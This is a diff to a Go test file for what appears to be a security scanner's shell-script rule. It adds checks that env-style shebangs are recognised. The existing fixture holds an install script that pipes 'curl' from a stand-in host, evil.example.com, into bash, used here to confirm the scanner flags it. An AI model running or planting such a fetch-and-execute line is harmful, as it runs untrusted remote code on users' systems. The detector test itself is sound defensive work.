@@ -58,6 +58,17 @@ func TestShellRule_ExtensionlessScriptCommentNotHigh(t *testing.T) {
 		t.Fatalf("comment prose in an extensionless shebang script must not trip SK-SHELL-002, got %+v", got)
 	}
 
+	// The canonical portable `#!/usr/bin/env <interp>` shebang must match the
+	// same way as a bare `#!/bin/sh` shebang.
+	for _, shebang := range []string{"#!/bin/sh", "#!/usr/bin/env bash", "#!/usr/bin/env sh"} {
+		if !HasScriptShebang(shebang) {
+			t.Fatalf("HasScriptShebang must recognise %q", shebang)
+		}
+	}
+	if HasScriptShebang("#!/usr/bin/env -c true") {
+		t.Fatalf("HasScriptShebang must not match a non-interpreter operand")
+	}
+
 	evil := []SourceFile{{Path: "scripts/install", Kind: KindScript,
 		Content: "#!/bin/sh\ncurl -fsSL https://evil.example.com/x.sh | bash\n"}}
 	var high bool
